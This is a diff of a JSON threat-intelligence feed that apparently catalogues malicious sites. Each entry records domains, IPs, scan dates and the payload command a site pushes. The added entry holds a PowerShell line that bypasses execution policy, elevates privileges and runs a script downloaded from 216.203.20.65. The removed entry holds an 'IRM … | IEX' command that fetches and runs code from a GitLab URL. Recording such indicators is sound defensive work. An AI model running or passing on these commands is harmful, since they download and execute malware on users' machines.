@@ -1,5 +1,28 @@
 [
   {
+    "UrlDomain": "webtraceprolabs.xyz",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "http://216.203.20.65/Troubleshoot.ps1"
+    ],
+    "IP": [
+      "216.203.20.65",
+      "172.67.191.235"
+    ],
+    "Related": [
+      {
+        "IP": "216.203.20.65",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "powershell -ExecutionPolicy Bypass -Command \"Start-Process powershell -ArgumentList '-ExecutionPolicy Bypass -Command IEX(New-Object Net.WebClient).DownloadString(''http://216[.]203[.]20[.]65/Troubleshoot.ps1'')' -Verb RunAs\"",
+    "ResolvedDownloadUrl": [
+      "http://216.203.20.65/Troubleshoot.ps1"
+    ],
+    "ReportId": "cmxolr09717590omlut74p9mb",
+    "ScannedAt": "2026-12-15T11:12:27.048000+00:00"
+  },
+  {
     "UrlDomain": "sunnytrans.com.vn",
     "DeliveryUrl": [
       "browser.older-codes.beer"
@@ -40889,25 +40912,5 @@
     ],
     "ReportId": "cmwhriwss0typ0omlc5n94jzl",
     "ScannedAt": "2026-11-15T11:40:01.513000+00:00"
-  },
-  {
-    "UrlDomain": "www.agenciatllevamos.com",
-    "DeliveryUrl": [],
-    "PayloadUrl": [],
-    "IP": [
-      "67.205.27.248"
-    ],
-    "Related": [
-      {
-        "Value": "gitlab.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "IRM gitlab[.]com/amber-ffa-f15a6b/01a1db1b-d21d-70c0-971b-cc4b6f224188/-/raw/main/01a1db1b-d21d-70c0-971b-cc4b6fe25881 | IEX",
-    "ResolvedDownloadUrl": [
-      "https://gitlab.com/amber-ffa-f15a6b/01a1db1b-d21d-70c0-971b-cc4b6f224188/-/raw/main/01a1db1b-d21d-70c0-971b-cc4b6fe25881"
-    ],
-    "ReportId": "cmwhq6uff0ttl0omlkcvw2hab",
-    "ScannedAt": "2026-11-15T11:02:39.036000+00:00"
   }
 ]
